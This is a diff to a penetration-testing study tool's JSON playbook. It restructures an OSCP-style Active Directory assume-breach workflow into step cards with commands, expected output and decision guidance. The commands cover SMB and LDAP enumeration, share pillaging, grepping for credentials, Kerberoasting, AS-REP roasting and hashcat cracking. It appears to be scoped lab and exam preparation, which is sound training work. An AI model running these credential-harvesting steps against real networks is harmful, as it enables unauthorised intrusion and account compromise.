@@ -8804,25 +8804,50 @@
  },
  {
   "id": "v3-ad-identify",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Identify the hosts — which is the DC & what's the domain (SCAN FIRST)",
-  "description": "Assume-breach hands you IPs + one credential but NOT the domain name or DC hostname — you DISCOVER those by fingerprinting, before anything else. nxc smb prints each host's OS, hostname (name:) and domain (domain:); the Windows Server advertising Kerberos/LDAP is your DC. Read the domain name here — you plug it into every later command, and into /etc/hosts in the NEXT step. Only once you know dc01.<domain> can you add it to /etc/hosts.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 1,
+  "env": "kali",
+  "title": "Fingerprint the assigned hosts",
+  "objective": "Establish which of your assigned IPs are alive and what each one runs, before you touch the domain at all.",
+  "description": "Assume-breach hands you target IPs and a credential, but not the domain name, the DC, or which host is which. You discover that by fingerprinting. Scan only the IPs you were assigned.",
+  "prereqs": [
+   {
+    "text": "Assigned target IPs entered in the workspace",
+    "need": "target"
+   }
+  ],
   "commands": [
    {
-    "cmd": "nxc smb $SUBNET",
-    "explanation": "No-cred SMB sweep of the /24 — fingerprints every host (OS, name:, domain:, signing). Spot the DC and read the domain name off the (domain:...) field"
-   },
-   {
-    "cmd": "nxc smb $IP -u user -p 'password'",
-    "explanation": "Authenticated fingerprint of a target — confirms your starting cred works AND shows the exact domain to use everywhere (no -d needed to see it)"
-   },
-   {
-    "cmd": "nmap -p88,135,139,389,445,464,636,3268,5985 -sV -Pn $IP",
-    "explanation": "Confirm the DC role: Kerberos(88) + LDAP(389) + SMB(445) + WinRM(5985) = Domain Controller"
+    "cmd": "nmap -p88,135,139,389,445,464,636,3268,3389,5985 -sV -Pn $IP",
+    "explanation": "Fingerprints the AD-relevant ports on the ONE host in Target IP — repeat per assigned host"
    },
    {
     "cmd": "sudo nmap -p- --min-rate 4000 -Pn $IP -oN nmap-full-$IP.txt",
-    "explanation": "Full TCP on each host so you know every service (web, MySQL, WinRM...) before you commit to a path"
+    "explanation": "Full TCP range on this single host, so nothing non-standard is missed"
+   }
+  ],
+  "expected": "A per-host service list. On a DC expect 88 (Kerberos), 389/636 (LDAP), 3268 (Global Catalog) and 445 open together. Member servers usually show 135/139/445 and often 3389 or 5985.",
+  "interpretation": "Each scan above covers the single host currently in Target IP, not the whole set — switch workspace and rerun for each assigned IP. Ports tell you the role: Kerberos and LDAP together mean you are almost certainly looking at a domain controller. Absence of 5985 means nothing about whether a host is a DC.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Every assigned host fingerprinted and its open ports recorded"
+   },
+   {
+    "set": "review",
+    "when": "A host did not respond at all — confirm the IP and that your VPN route is up"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $SUBNET",
+    "explanation": "Sweeps the whole /24 for SMB hosts",
+    "note": "SCOPE WARNING: this reaches beyond your assigned IPs. Only run it if the exam or lab guide puts the subnet in scope."
+   },
+   {
+    "cmd": "nmap -sn $SUBNET",
+    "explanation": "Ping sweep of the /24",
+    "note": "Same scope warning. Prefer scanning the IPs you were actually given."
    }
   ],
   "links": [
@@ -8849,22 +8874,103 @@
   ]
  },
  {
-  "id": "v3-ade-0",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Add the DC to /etc/hosts + validate your cred",
-  "description": "First moves when you start the AD set: add the DC to /etc/hosts so Kerberos and AD tools can resolve names (not just an IP), then confirm your starting credential actually works against the DC before you go further. You do NOT need to export shell variables by hand — Atlas auto-fills $IP / $DC_IP / $SUBNET and drops your active credential into every command. Just set that credential in the Loot panel.",
+  "id": "v4-ad-02-dc",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 2,
+  "env": "kali",
+  "title": "Identify the domain and the domain controller",
+  "objective": "Learn the domain name (FQDN and NetBIOS), the DC hostname, and which assigned IP is the DC.",
+  "description": "Everything downstream — Kerberos, LDAP base DNs, BloodHound — needs the real domain name and the DC address. An unauthenticated SMB probe usually gives you all of it for free.",
+  "prereqs": [
+   {
+    "text": "Hosts fingerprinted (step 1)",
+    "need": "target"
+   }
+  ],
   "commands": [
    {
-    "cmd": "echo \"$DC_IP  dc01.domain.local domain.local\" | sudo tee -a /etc/hosts",
-    "explanation": "Add the DC to /etc/hosts — Kerberos and many AD tools need name resolution, not just an IP"
+    "cmd": "nxc smb $IP",
+    "explanation": "No credential needed: the SMB banner returns hostname, domain and signing state"
+   }
+  ],
+  "expected": "A banner line such as: SMB  $IP  445  DC01  [*] Windows Server 2022 Build 20348 (name:DC01) (domain:corp.local) (signing:True) (SMBv1:False)",
+  "interpretation": "name: is the hostname, domain: is the AD domain. A host advertising Kerberos (88) and LDAP (389) and requiring SMB signing is the domain controller. WinRM (5985) is NOT a requirement for a domain controller — it is merely common in labs, so do not use its presence or absence to decide. Put the domain into the workspace Domain field and mark the DC host Role = AD · DC: every command below then fills in the real values instead of placeholders.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Domain name and DC identified, and both recorded in the workspace"
    },
    {
-    "cmd": "cat /etc/hosts | grep $DC_IP",
-    "explanation": "Verify the entry landed"
+    "set": "review",
+    "when": "SMB returns a hostname but no domain — the host may be standalone, or signing may block the null probe"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nmap -p389 --script ldap-rootdse $IP",
+    "explanation": "RootDSE leaks the naming context (base DN) without credentials"
    },
    {
-    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local",
-    "explanation": "Confirm your active cred works against the DC before continuing (auto-filled from the Loot panel)"
+    "cmd": "ldapsearch -x -H ldap://$IP -s base -b \"\" namingContexts defaultNamingContext",
+    "explanation": "Anonymous RootDSE read — returns DC=corp,DC=local style base DN"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "If the null probe is refused, an authenticated probe returns the same banner"
+   }
+  ],
+  "tools": [],
+  "links": []
+ },
+ {
+  "id": "v3-ade-0",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 3,
+  "env": "kali",
+  "title": "Resolve names and sync time",
+  "objective": "Make Kerberos usable: the DC resolvable by name, and your clock inside the DC's tolerance.",
+  "description": "Kerberos authenticates to service names, not IPs, and refuses tickets when clocks drift more than five minutes. Both failures look like mysterious auth errors later, so fix them now.",
+  "prereqs": [
+   {
+    "text": "Domain name known (step 2)",
+    "need": "domain"
+   },
+   {
+    "text": "DC host marked Role = AD · DC",
+    "need": "dc"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "echo \"$DC_IP  $DC_HOST.domain.local domain.local $DC_HOST\" | sudo tee -a /etc/hosts",
+    "explanation": "Adds the DC under its FQDN, the bare domain and its short name"
+   },
+   {
+    "cmd": "sudo rdate -n $DC_IP || sudo ntpdate -u $DC_IP",
+    "explanation": "Aligns your clock to the DC's — rdate ships with Kali, ntpdate may need installing"
+   }
+  ],
+  "expected": "The /etc/hosts line echoed back, and a time value returned by the sync command. `nslookup $DC_HOST.domain.local` or a plain `ping $DC_HOST` should then resolve.",
+  "interpretation": "If Kerberos tools later return KRB_AP_ERR_SKEW your clock has drifted again — re-run the sync. KDC_ERR_S_PRINCIPAL_UNKNOWN or a name that will not resolve usually means the /etc/hosts entry is missing or misspelled. NTLM-based commands (most nxc usage) work without either fix, which is why this step is easy to skip and then painful.",
+  "decision": [
+   {
+    "set": "done",
+    "when": "DC resolves by name and the clock is synced"
+   },
+   {
+    "set": "blocked",
+    "when": "Time sync refused and Kerberos tooling returns skew errors"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "sudo timedatectl set-ntp off && sudo rdate -n $DC_IP",
+    "explanation": "Stops systemd re-syncing your clock to real time and undoing the DC alignment"
+   },
+   {
+    "cmd": "echo \"nameserver $DC_IP\" | sudo tee /etc/resolv.conf",
+    "explanation": "Uses the DC as DNS resolver instead of maintaining /etc/hosts by hand",
+    "note": "This replaces your DNS config for the whole box. Keep a copy of the original."
    }
   ],
   "links": [
@@ -8896,21 +9002,61 @@
  },
  {
   "id": "v3-ad-0",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Validate your cred & sweep the subnet",
-  "description": "You're handed a domain cred — set it as your active cred first. Sweep the whole /24 to map every domain host, see which protocols are open, and find where your cred is ALREADY local admin (Pwn3d!). Then pull users, groups, shares and the password policy from the DC. Kerberoasting / AS-REP roasting live in Credential Attacks — don't roast here.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 4,
+  "env": "kali",
+  "title": "Validate the starting credential",
+  "objective": "Prove the handed credential actually authenticates to the domain, before building anything on top of it.",
+  "description": "Set the credential as the active cred in Loot first — every command on every card then fills it in automatically. Validate against the DC, because a domain credential that works anywhere works there.",
+  "prereqs": [
+   {
+    "text": "Starting credential saved in Loot and set active",
+    "need": "cred"
+   },
+   {
+    "text": "Domain name known (step 2)",
+    "need": "domain"
+   },
+   {
+    "text": "DC identified (step 2)",
+    "need": "dc"
+   }
+  ],
   "commands": [
    {
-    "cmd": "nxc_plus -t $SUBNET -u user -p 'password' -d domain.local",
-    "explanation": "Subnet sweep — every domain host, open protocols, and where you're ALREADY local admin (Pwn3d!). The single most useful first move"
+    "cmd": "nxc smb $DC_IP -u user -p 'password' -d domain.local",
+    "explanation": "The single authoritative check that this credential is valid in the domain"
+   }
+  ],
+  "expected": "SMB  $DC_IP  445  DC01  [+] domain.local\\user:password — the [+] is the whole result. \"(Pwn3d!)\" additionally means that account is a local admin on that host.",
+  "interpretation": "A [+] means valid. STATUS_LOGON_FAILURE means the credential is wrong — re-read it for transcription errors before assuming it is dead. STATUS_ACCOUNT_LOCKED_OUT means stop: do not spray or retry, you will keep it locked. STATUS_PASSWORD_MUST_CHANGE means the credential is genuine but needs resetting (smbpasswd -r $DC_IP -U user). STATUS_NOT_SUPPORTED usually means NTLM is disabled and you must authenticate with Kerberos instead. Note the distinction that matters all the way down this workflow: a tool erroring is not the same as a tool working and finding nothing.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "[+] returned — credential valid; record it as validated in Loot"
    },
    {
-    "cmd": "nxc smb $SUBNET -u user -p 'password' -d domain.local",
-    "explanation": "Plain SMB sweep across the /24 — fallback if nxc_plus isn't set up; (Pwn3d!) = local admin on that host"
+    "set": "blocked",
+    "when": "Account locked out, or must-change-password blocks use"
    },
    {
-    "cmd": "nxc smb $DC_IP -u 'user' -p 'password' -d domain.local --shares --users --groups --pass-pol 2>&1 | tee ad-initial-enum.txt",
-    "explanation": "Validate against the DC and pull users (your spray/roast list), groups, shares and password policy in one shot"
+    "set": "review",
+    "when": "Credential rejected — verify the exact string, the domain, and whether it is a local rather than domain account"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' --local-auth",
+    "explanation": "Treats the credential as a LOCAL account on that host instead of a domain account"
+   },
+   {
+    "cmd": "impacket-getTGT domain.local/user:password -dc-ip $DC_IP",
+    "explanation": "Validates via Kerberos and yields a .ccache — the fallback when NTLM is refused",
+    "note": "Then: export KRB5CCNAME=user.ccache and add -k -no-pass to impacket commands."
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local",
+    "explanation": "Confirms the credential over LDAP as well, which some hardened DCs allow when SMB is restricted"
    }
   ],
   "links": [
@@ -8945,38 +9091,223 @@
   ]
  },
  {
-  "id": "v3-ad-2",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "LDAP & domain enumeration",
-  "description": "LDAP is the whole AD structure — users, computers, groups, descriptions (passwords hide there) and privileged accounts. Lead with nxc ldap (stock Kali, structured output + modules); it IS the explained ldapsearch wrapper. Drop to raw ldapsearch -x only for a custom filter nxc has no module for. nxc_plus does the whole LDAP + roast + delegation sweep in one shot.",
+  "id": "v4-ad-05-hosts",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 5,
+  "env": "kali",
+  "title": "Authenticated host and service enumeration",
+  "objective": "Establish, for every assigned host, whether your credential authenticates and whether it grants local administrator.",
+  "description": "One validated domain credential rarely has the same rights everywhere. This is the step that finds the host where you are unexpectedly an admin.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "More than one assigned host in the workspace",
+    "need": "hosts"
+   }
+  ],
   "commands": [
    {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M get-desc-users",
-    "explanation": "START HERE: users with descriptions — passwords hide in them. Highest-yield first move"
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local",
+    "explanation": "Authenticates to this host — \"(Pwn3d!)\" means local admin here"
    },
+   {
+    "cmd": "nxc_plus -t $IP -u user -p 'password' -d domain.local",
+    "explanation": "Your wrapper: sweeps SMB, LDAP, WinRM, MSSQL, RDP and SSH with the one credential"
+   }
+  ],
+  "expected": "A [+] per host you can authenticate to, with \"(Pwn3d!)\" appended where the account is a local admin. Protocols that refuse the credential simply return [-].",
+  "interpretation": "(Pwn3d!) on any host is the single most valuable finding in this phase — it means code execution, and usually credentials in memory. A [+] without (Pwn3d!) still matters: it confirms the account is a valid domain principal on that box. Record which protocols answered on which host; WinRM or RDP access decides how you will return later.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Authentication results recorded for every assigned host, with admin rights noted"
+   },
+   {
+    "set": "done_none",
+    "when": "Credential authenticates but grants no local admin anywhere — a complete, useful result"
+   },
+   {
+    "set": "review",
+    "when": "A host refuses the credential while others accept it — may be a local-only or restricted account"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc winrm $IP -u user -p 'password' -d domain.local",
+    "explanation": "Checks WinRM specifically — a [+] here means evil-winrm will give you a shell"
+   },
+   {
+    "cmd": "nxc mssql $IP -u user -p 'password' -d domain.local",
+    "explanation": "Domain credential against MSSQL — often overlooked, and a common route to SYSTEM"
+   },
+   {
+    "cmd": "nxc rdp $IP -u user -p 'password' -d domain.local",
+    "explanation": "Confirms RDP before you spend time on xfreerdp"
+   }
+  ],
+  "tools": [],
+  "links": []
+ },
+ {
+  "id": "v3-ade-5",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 6,
+  "env": "kali",
+  "title": "SMB shares and accessible resources",
+  "objective": "Find every share your credential can read, and get the files out of the interesting ones.",
+  "description": "Moved early deliberately: shares are the cheapest route to a second credential in the OSCP AD set. Scripts, installer configs and handover notes left on a readable share routinely hold passwords.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   }
+  ],
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
+    "explanation": "Lists shares on this host with your READ/WRITE permission against each"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local -M spider_plus",
+    "explanation": "Walks every readable share and indexes the filenames to /tmp — read the JSON, then fetch what looks useful"
+   }
+  ],
+  "expected": "A share table: ADMIN$, C$, IPC$ and NETLOGON/SYSVOL are default. Anything else — Dev, Backups, Finance, Software — is what you came for. READ or WRITE appears beside the shares you can use.",
+  "interpretation": "A readable non-default share is a finding. SYSVOL and NETLOGON exist only on a domain controller, so target those at $DC_IP; a member server answers NT_STATUS_BAD_NETWORK_NAME for them, which is expected and not an error on your part. WRITE access to a share reachable by other users is a lateral-movement opportunity, not just a finding. If the share list is only the defaults with no readable extras, this check is complete and found nothing — that is a result, not a failure.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Readable non-default shares found and their contents pulled and searched"
+   },
+   {
+    "set": "done_none",
+    "when": "Only default shares, nothing readable beyond them — check complete"
+   },
+   {
+    "set": "review",
+    "when": "Shares listed but access denied throughout — revisit with a better credential later"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
+    "explanation": "Recursively downloads SYSVOL from the DC — scripts there often contain credentials"
+   },
+   {
+    "cmd": "grep -rniE 'password|passwd|credential|secret|cpassword' ./ 2>/dev/null",
+    "explanation": "Searches everything you downloaded for credential material"
+   },
+   {
+    "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
+    "explanation": "Alternative share browser with a readable recursive tree"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider_plus --share 'ShareName'",
+    "explanation": "Indexes one named share rather than all of them"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "NetExec",
+    "url": "https://github.com/Pennyw0rth/NetExec"
+   },
+   {
+    "label": "smbmap",
+    "url": "https://github.com/ShawnDEvans/smbmap"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "guides": [
+   {
+    "title": "SYSVOL & NETLOGON are DC-only shares",
+    "text": "SYSVOL and NETLOGON exist ONLY on Domain Controllers (the replicated GPO/script shares) and they ALWAYS exist on a DC — auto-created, required by AD — so hardcoding those names is safe. A member/workstation has neither (//<member>/SYSVOL = NT_STATUS_BAD_NETWORK_NAME), so point them at the DC ($DC_IP). CUSTOM shares vary per box — never hardcode those: list them first with --shares, then spider the interesting ones."
+   }
+  ]
+ },
+ {
+  "id": "v3-ad-2",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 7,
+  "env": "kali",
+  "title": "LDAP: users, groups, computers and account properties",
+  "objective": "Build the domain inventory — who exists, which groups matter, which hosts are joined, and which accounts carry risky properties.",
+  "description": "One consolidated LDAP pass. This replaces what used to be three separate tasks running the same queries through nxc, ldapsearch and windapsearch; the raw and third-party equivalents are under Alternatives if you need them.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "DC identified — LDAP lives on the DC",
+    "need": "dc"
+   }
+  ],
+  "commands": [
    {
     "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --users",
-    "explanation": "All domain users = your spray/roast list. Pipe to users.txt for Kerberoast/AS-REP/spraying"
+    "explanation": "Every user account with its description, last-set and lockout state"
    },
    {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --admin-count",
-    "explanation": "adminCount=1 accounts = privileged/protected users — your high-value targets"
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local -M get-desc-users",
+    "explanation": "Just the description fields — administrators really do leave passwords here"
    },
    {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --trusted-for-delegation --password-not-required",
-    "explanation": "Delegation-enabled + PASSWD_NOTREQD accounts — common escalation paths (try a blank password on NOTREQD)"
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --password-not-required --trusted-for-delegation",
+    "explanation": "Flags accounts exempt from password policy, and hosts trusted for unconstrained delegation"
+   }
+  ],
+  "expected": "A user list with descriptions, then a (possibly empty) set of accounts carrying the queried flags. A valid credential against a healthy DC always returns the user list; an empty result for a flag query means no accounts carry that flag.",
+  "interpretation": "Read the descriptions first — that is where a free second credential most often sits. On the flags: PASSWD_NOTREQD means the account is exempt from the password-length requirement, NOT that its password is blank; it is worth testing an empty password and worth noting, but it proves nothing by itself. adminCount=1 is stamped on an account that is, or once was, in a protected group, and AdminSDHolder leaves it set after the account is removed from that group — so treat it as \"worth investigating\", never as proof of current privilege; confirm present membership by reading the group itself. Unconstrained delegation on a computer is a serious finding worth following up in BloodHound.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "User, group and computer inventory captured, with notable account properties recorded"
    },
    {
-    "cmd": "nxc_plus -t $DC_IP -u user -p 'password' -d domain.local",
-    "explanation": "nxc_plus one-shot: runs the LDAP enum + Kerberoast + AS-REP + delegation checks together (your wrapper — not on exam Kali, so know the nxc commands above too)"
+    "set": "done_none",
+    "when": "Inventory captured and no accounts carry risky properties — complete, nothing to chase"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description memberOf",
-    "explanation": "RAW FALLBACK: custom LDAP filter when nxc has no module — returns LDIF you grep. This one = users + descriptions + groups"
+    "set": "review",
+    "when": "LDAP binds but returns far fewer objects than expected — you may be reading a filtered OU, so re-check the base DN"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(objectClass=user)' sAMAccountName description",
+    "explanation": "Raw LDAP equivalent — use when you need a filter nxc does not expose"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(adminCount=1))' sAMAccountName",
-    "explanation": "RAW FALLBACK example: arbitrary filter (adminCount=1). Swap the filter for anything nxc can't do"
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(adminCount=1))' sAMAccountName memberOf",
+    "explanation": "Accounts stamped adminCount=1, with memberOf so you can check CURRENT membership"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --groups",
+    "explanation": "Group inventory, including the membership of the privileged groups"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --computers",
+    "explanation": "Domain-joined computer accounts with their OS versions"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --pass-pol",
+    "explanation": "Password and lockout policy — read this BEFORE any spraying so you do not lock accounts"
    }
   ],
   "links": [
@@ -9027,92 +9358,65 @@
   ]
  },
  {
-  "id": "v3-ade-3",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "windapsearch enumeration",
-  "description": "windapsearch is a fast LDAP enumerator for privileged users, computers and delegation. It is NOT on stock Kali — install it (command 1, do this in PREP), OR skip it entirely: every query it runs is covered by nxc ldap, which is built in (fallback commands at the bottom).",
-  "commands": [
-   {
-    "cmd": "sudo apt install -y python3-ldap python3-dnspython && git clone https://github.com/ropnop/windapsearch ~/tools/windapsearch && sudo ln -sf ~/tools/windapsearch/windapsearch.py /usr/local/bin/windapsearch && sudo chmod +x ~/tools/windapsearch/windapsearch.py",
-    "explanation": "INSTALL FIRST (not on stock Kali): deps + clone + a /usr/local/bin wrapper so 'windapsearch' runs anywhere. If deps fight you, just use the nxc fallback below"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --da",
-    "explanation": "List Domain Admin members"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --privileged-users",
-    "explanation": "All privileged users (DA, EA, Schema Admins, Account Operators, etc.)"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --computers",
-    "explanation": "All domain computers with OS versions"
-   },
-   {
-    "cmd": "windapsearch -d domain.local --dc-ip $DC_IP -u user@domain.local -p 'password' --unconstrained-computers",
-    "explanation": "Computers with unconstrained delegation — high-value targets"
-   },
-   {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' --admin-count",
-    "explanation": "FALLBACK (nxc built in, no install): lists adminCount=1 accounts = privileged/protected users"
-   },
-   {
-    "cmd": "nxc ldap $DC_IP -u user -p 'password' --computers --trusted-for-delegation --password-not-required",
-    "explanation": "FALLBACK: all computers + accounts flagged for (unconstrained) delegation + PASSWD_NOTREQD — windapsearch's --computers/--unconstrained in one"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – AD Methodology",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
-   },
-   {
-    "label": "The Hacker Recipes",
-    "url": "https://www.thehacker.recipes/ad/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "windapsearch",
-    "url": "https://github.com/ropnop/windapsearch"
-   },
-   {
-    "label": "ldapdomaindump",
-    "url": "https://github.com/dirkjanm/ldapdomaindump"
-   }
-  ],
-  "guides": [
-   {
-    "label": "AD User Enumeration Guide",
-    "url": "https://www.hackingarticles.in/active-directory-user-enumeration-a-comprehensive-guide/"
-   },
-   {
-    "title": "windapsearch not found? Use nxc",
-    "text": "'windapsearch: command not found' means it isn't installed (it's not on stock Kali). Install it with command 1 during prep, or skip it — nxc ldap covers all of it and ships with Kali: --admin-count (privileged users), --users / --groups / --computers, --trusted-for-delegation (unconstrained), --password-not-required, --dc-list. The LDAP enumeration step also has raw ldapsearch equivalents."
-   }
-  ]
- },
- {
   "id": "v3-ade-6",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "SPN scanning for target services",
-  "description": "Service Principal Names reveal what services run on which machines. Find SQL servers, Exchange, IIS, and other high-value targets without port scanning.",
+  "phase": "AD Set: Assume-Breach Workflow",
+  "step": 8,
+  "env": "kali",
+  "title": "Kerberos account and service configuration",
+  "objective": "Identify accounts whose Kerberos configuration is attackable: service accounts with SPNs, accounts without pre-authentication, and delegation settings.",
+  "description": "SPN discovery and the Kerberos account checks are one phase, because they read the same attributes and lead to the same two attacks — Kerberoasting and AS-REP roasting.",
+  "prereqs": [
+   {
+    "text": "Credential validated (step 4)",
+    "need": "cred"
+   },
+   {
+    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
+    "need": "dc"
+   }
+  ],
   "commands": [
    {
     "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP",
-    "explanation": "List all user accounts with SPNs — Kerberoastable + reveals service locations"
+    "explanation": "Lists USER accounts with a registered SPN — these are the Kerberoastable ones"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(servicePrincipalName=*MSSQL*)' sAMAccountName servicePrincipalName",
-    "explanation": "Find SQL Server instances via SPN (MSSQLSvc/)"
+    "cmd": "impacket-GetNPUsers domain.local/ -usersfile users.txt -dc-ip $DC_IP -no-pass",
+    "explanation": "AS-REP roasting: accounts with pre-auth disabled hand out a crackable hash with no credential at all"
+   }
+  ],
+  "expected": "GetUserSPNs prints a table of ServicePrincipalName, Name, MemberOf and PasswordLastSet, or nothing but the header. GetNPUsers either prints $krb5asrep$ hashes or reports that each user has pre-authentication enabled.",
+  "interpretation": "GetUserSPNs enumerates SPNs registered on USER accounts only, and that is the point: user-account passwords are human-chosen and crackable. Computer accounts also hold SPNs, but their passwords are 120-character machine-generated values, so roasting them is not worthwhile — do not confuse the two. A registered SPN proves only that the SPN is registered in AD; it does not prove the service is currently running or reachable, so confirm with a port scan before treating it as a live target. An empty result here is a genuine, complete finding: this domain has no conventional service accounts to roast. Mark it \"Complete — no findings\" and move on, rather than re-running the command with different tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "SPN or AS-REP hashes obtained — hand them to hashcat and record the result"
    },
    {
-    "cmd": "Get-DomainUser -SPN | Select-Object samaccountname,serviceprincipalname",
-    "explanation": "[WIN · PowerView] PowerView: list all SPNs — MSSQLSvc = SQL, HTTP = web, exchangeMDB = Exchange"
+    "set": "done_none",
+    "when": "Command ran cleanly and no user accounts carry SPNs / no accounts lack pre-auth — the check is COMPLETE"
    },
    {
-    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(servicePrincipalName=*)' sAMAccountName servicePrincipalName | grep -E 'sAMAccountName|servicePrincipalName'",
-    "explanation": "Full SPN dump via LDAP — map all services across the domain"
+    "set": "blocked",
+    "when": "KRB_AP_ERR_SKEW or principal-unknown errors — fix time sync and name resolution in step 3 first"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --kerberoasting kerb.out",
+    "explanation": "Finds and roasts SPN accounts in one step, writing hashes to a file"
+   },
+   {
+    "cmd": "nxc ldap $DC_IP -u user -p 'password' -d domain.local --asreproast asrep.out",
+    "explanation": "AS-REP roasting driven from your validated credential instead of a username list"
+   },
+   {
+    "cmd": "ldapsearch -x -H ldap://$DC_IP -D 'user@domain.local' -w 'password' -b 'DC=domain,DC=local' '(&(objectClass=user)(servicePrincipalName=*))' sAMAccountName servicePrincipalName",
+    "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerb.out /usr/share/wordlists/rockyou.txt",
+    "explanation": "Cracks Kerberoast (TGS-REP) hashes. AS-REP hashes are mode 18200."
    }
   ],
   "links": [
@@ -9143,116 +9447,69 @@
   ]
  },
  {
-  "id": "v3-ade-5",
-  "phase": "AD Set: Initial Enumeration",
-  "title": "Network share enumeration & pillaging",
-  "description": "Domain shares often contain scripts with hardcoded passwords, config files, and sensitive documents. Systematically enumerate and search them all.",
-  "commands": [
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --shares",
-    "explanation": "List all shares with read/write permissions"
-   },
-   {
-    "cmd": "smbmap -H $IP -u user -p 'password' -d domain.local -r --depth 3",
-    "explanation": "Recursive listing of all shares — 3 levels deep"
-   },
-   {
-    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --spider_plus --share 'ShareName'",
-    "explanation": "Spider a specific share: lists all files, downloads interesting ones"
-   },
-   {
-    "cmd": "smbclient //$DC_IP/SYSVOL -U 'domain.local/user%password' -c 'recurse;prompt;mget *'",
-    "explanation": "Download entire SYSVOL — may contain GPP passwords, scripts, configs"
-   },
-   {
-    "cmd": "grep -rni 'password\\|passwd\\|credential\\|secret' ./SYSVOL/ 2>/dev/null",
-    "explanation": "Search downloaded SYSVOL content for credentials"
-   }
-  ],
-  "links": [
-   {
